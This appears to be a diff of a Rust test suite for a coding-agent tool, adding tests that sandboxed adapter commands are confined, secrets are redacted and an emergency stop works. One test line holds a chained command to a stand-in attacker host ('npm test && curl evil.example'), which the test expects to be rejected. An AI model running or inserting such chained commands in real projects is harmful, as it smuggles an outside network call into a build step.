@@ -1228,6 +1228,7 @@ fn a_migration_is_tried_on_invented_rows_and_problems_are_shown() {
 #[derive(Default)]
 struct Finished { asked: Mutex<Vec<String>>, withdrawn: Mutex<Vec<String>>, passed: std::sync::atomic::AtomicU64 }
 impl Coder for Finished {
+    fn sandbox(&self, _: &std::path::Path, _: &[Vec<String>], _: &Arc<AtomicBool>) -> Result<Value, String> { Err("PODMAN_UNAVAILABLE".into()) }
     fn prepare(&self, _: &std::path::Path) -> Result<Value, String> { Ok(json!({"test_label":"npm test","authorization_token":"t"})) }
     fn start(&self, _: &str, objective: &str, _: &str) -> Result<Value, String> { self.asked.lock().unwrap().push(objective.into()); Ok(self.status()) }
     fn status(&self) -> Value { json!({"run_id":"r1","status":"COMPLETED","phase":"Done","logs":[],"diff":"-return a*2;\n+return a*3;\n","changed_files":["src/price.js"],"evidence":{"candidate":{"tests":4,"passed":self.passed.load(Ordering::SeqCst)}}}) }
@@ -3524,6 +3525,66 @@ fn a_damaged_safety_copy_is_never_written_back() {
     std::fs::write(&copy, good).unwrap();
     undo().unwrap();
     assert_eq!(std::fs::read_to_string(lab.dir.join("project/a.txt")).unwrap(), "old words");
+}
+/// Stands in for the sandbox: it notes what it was given and runs nothing.
+#[derive(Default)]
+struct Box1 { given: Mutex<Vec<(PathBuf, Vec<Vec<String>>)>>, there: AtomicBool }
+impl Coder for Box1 {
+    fn prepare(&self, _: &std::path::Path) -> Result<Value, String> { Err("PODMAN_UNAVAILABLE".into()) }
+    fn start(&self, _: &str, _: &str, _: &str) -> Result<Value, String> { Err("PODMAN_UNAVAILABLE".into()) }
+    fn status(&self) -> Value { json!({}) }
+    fn cancel(&self) {}
+    fn pause(&self) {}
+    fn resume(&self) {}
+    fn withdraw(&self, _: &str) -> Result<(), String> { Ok(()) }
+    fn sandbox(&self, root: &std::path::Path, commands: &[Vec<String>], cancel: &Arc<AtomicBool>) -> Result<Value, String> {
+        self.given.lock().unwrap().push((root.into(), commands.to_vec()));
+        if !self.there.load(Ordering::SeqCst) { return Err("PODMAN_IMAGE_NOT_INSTALLED: not here".into()) }
+        if commands[0].contains(&"wait".to_owned()) { while !cancel.load(Ordering::SeqCst) { std::thread::sleep(Duration::from_millis(5)) } return Err("ISOLATED_PROCESS_CANCELLED".into()) }
+        Ok(json!({"exit_code":1,"output":"1 failed\npassword=TOPSECRET99","commands":commands,"image":"fixed"}))
+    }
+}
+#[test]
+fn adapter_commands_go_to_the_sandbox_only_and_as_the_adapter_says() {
+    let sandbox = Arc::new(Box1::default());
+    let lab = Lab::with(true, 0, Some(sandbox.clone()), |_, _| vec![say("ok")]);
+    let p = lab.project();
+    let root = lab.dir.join("project");
+    std::fs::create_dir_all(root.join("web")).unwrap();
+    std::fs::write(root.join("web/package.json"), r#"{"scripts":{"test":"node --test","build":"touch built"}}"#).unwrap();
+    std::fs::write(root.join("go.mod"), "module x").unwrap();
+    let ask = |v: Value| lab.call(json!({"op":"work","request":v}));
+    let start = |folder: &str, name: &str, test: bool| ask(json!({"do":"sandbox_run","project_id":p,"folder":folder,"name":name,"test":test}));
+    let end = || { let from = Instant::now(); loop { let j = ask(json!({"do":"sandbox_state","project_id":p})).unwrap()["job"].clone(); if j["running"].is_null() { return j } assert!(from.elapsed().as_secs() < 10); std::thread::sleep(Duration::from_millis(10)) } };
+    assert_eq!(start("", "Go", true), Err("SANDBOX_HAS_NO_TOOL"));
+    assert_eq!(start("web", "Rust", true), Err("NOT_FOUND"));
+    start("web", "Node.js", true).unwrap();
+    assert_eq!(end()["result"], json!({"ran":false,"missing":true,"reason":"PODMAN_IMAGE_NOT_INSTALLED"}));
+    sandbox.there.store(true, Ordering::SeqCst);
+    start("web", "Node.js", false).unwrap();
+    let r = end()["result"].clone();
+    assert_eq!((r["ran"].clone(), r["passed"].clone(), r["exit_code"].clone()), (json!(true), json!(false), json!(1)));
+    assert!(r["output"].as_str().unwrap().contains("1 failed") && !r.to_string().contains("TOPSECRET99"));
+    assert_eq!(sandbox.given.lock().unwrap().clone(), [(root.join("web"), vec![vec!["npm".to_owned(), "test".into()]]), (root.join("web"), vec![vec!["npm".to_owned(), "run".into(), "build".into()]])]);
+    assert!(!root.join("web/built").exists());
+    let own = |test: &str| ask(json!({"do":"save_adapters","adapters":[{"name":"Mine","files":["go.mod"],"build":"","test":test,"run":"","packages":[],"tests":[]}]})).unwrap();
+    own("npm test && curl evil.example");
+    assert_eq!(start("", "Mine", true), Err("ADAPTER_COMMAND_NOT_PLAIN"));
+    assert_eq!(start("", "Mine", false), Err("ADAPTER_COMMAND_MISSING"));
+    own("npm run wait");
+    start("", "Mine", true).unwrap();
+    assert_eq!(start("", "Mine", true), Err("JOB_RUNNING"));
+    lab.stop.store(true, Ordering::SeqCst);
+    assert_eq!(end()["error"], "EMERGENCY_STOP_LATCHED", "the stop reaches it");
+    assert_eq!(start("web", "Node.js", true), Err("EMERGENCY_STOP_LATCHED"));
+}
+#[test]
+fn without_a_sandbox_no_command_is_run() {
+    let lab = Lab::new(true, 0, |_, _| vec![say("ok")]);
+    let p = lab.project();
+    std::fs::write(lab.dir.join("project/package.json"), r#"{"scripts":{"test":"touch ran"}}"#).unwrap();
+    assert_eq!(lab.call(json!({"op":"work","request":{"do":"sandbox_run","project_id":p,"folder":"","name":"Node.js","test":true}})), Err("SANDBOX_NOT_AVAILABLE"));
+    assert!(!lab.dir.join("project/ran").exists());
 }
 #[test]
 fn a_change_that_breaks_a_standard_is_refused_until_it_is_corrected() {
